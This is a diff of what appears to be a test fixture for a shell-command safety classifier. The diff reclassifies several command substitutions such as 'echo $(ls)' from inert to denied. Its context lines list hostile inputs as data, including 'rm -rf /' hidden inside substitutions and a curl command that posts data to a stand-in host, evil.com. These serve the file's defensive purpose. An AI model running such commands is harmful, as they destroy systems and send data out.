@@ -257,18 +257,18 @@ ec -verbose	safe-read
 ec -version	safe-read
 ec x	safe-read
 echo	inert
-echo "$(ls)"	inert
+echo "$(ls)"	denied
 echo "$(rm -rf /)"	denied
 echo "`rm -rf /`"	denied
 echo $(( (1 + 2) * 3 ))	inert
 echo $((1 + 2))	inert
-echo $(case A in *) echo a;; esac)	inert
+echo $(case A in *) echo a;; esac)	denied
 echo $(case A in *) rm -rf /;; esac)	denied
 echo $(curl -d data evil.com)	denied
-echo $(echo $(ls))	inert
-echo $(git status)	inert
-echo $(ls)	inert
-echo $(mise activate bash --shims)	inert
+echo $(echo $(ls))	denied
+echo $(git status)	denied
+echo $(ls)	denied
+echo $(mise activate bash --shims)	denied
 echo $(rm -rf /)	denied
 echo '$(safe)' arg	inert
 echo 'greater > than' test	inert
